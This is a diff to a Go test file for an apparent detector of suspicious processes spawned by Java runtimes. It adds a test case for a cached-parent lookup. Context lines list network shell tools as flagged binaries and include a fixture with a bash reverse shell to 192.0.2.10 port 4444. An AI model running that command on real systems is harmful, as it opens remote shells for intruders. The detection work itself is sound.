@@ -146,7 +146,7 @@ func TestIsJavaChildCandidate(t *testing.T) {
 		"/usr/bin/curl": true, "/usr/bin/wget": true, "/usr/bin/wget2": true, "/usr/bin/nc": true,
 		"/usr/bin/ncat": true, "/usr/bin/nc.openbsd": true, "/usr/bin/socat": true, "/usr/bin/telnet": true,
 		"/usr/bin/telnet.netkit": true, "/usr/bin/inetutils-telnet": true, "/usr/bin/tftp": true,
-		"/usr/lib/jvm/java-17-openjdk/lib/jspawnhelper": false,
+		"/usr/lib/jvm/java-17-openjdk/lib/jspawnhelper": false, "/usr/bin/java": false, "java": false,
 		"/usr/bin/git": false, "/usr/bin/python3": false, "/usr/bin/php": false,
 		"/usr/bin/curl-config": false, "/tmp/sh.bak": false, "": false,
 	}
@@ -429,6 +429,10 @@ func TestInspectJavaChild(t *testing.T) {
 			4100: {exe: "/usr/bin/dash", uid: 0, ppid: 4000, comm: "sh", argv: []string{"sh", "-c", "bash -i >& /dev/tcp/192.0.2.10/4444 0>&1"}},
 		}, start: JavaChildStart{PID: 4100, PPID: 4000, UID: 0, Program: "/bin/sh", Comm: "sh"},
 			want: &want{sev: alert.High, key: "uid:0:payload", contains: []string{"Reason: network redirect /dev/tcp"}}},
+		{name: "root JVM gone, cached", procs: map[int]javaProc{
+			4100: {exe: "/usr/bin/dash", uid: 0, ppid: 4000, comm: "sh", argv: []string{"sh", "-c", "id"}},
+		}, start: JavaChildStart{PID: 4100, PPID: 4000, UID: 0, Program: "/bin/sh", Comm: "sh"}, cache: true, cached: "/usr/bin/java",
+			want: &want{sev: alert.Warning, key: "uid:0:shell", contains: []string{"UID: 0", "exe: /usr/bin/java"}, lookups: 1}},
 		{name: "root start, parent not a JVM", procs: map[int]javaProc{
 			4000: {exe: "/usr/sbin/crond", uid: 0, ppid: 1, comm: "crond"},
 			4100: {exe: "/usr/bin/dash", uid: 0, ppid: 4000, comm: "sh", argv: []string{"sh", "-c", "id"}},
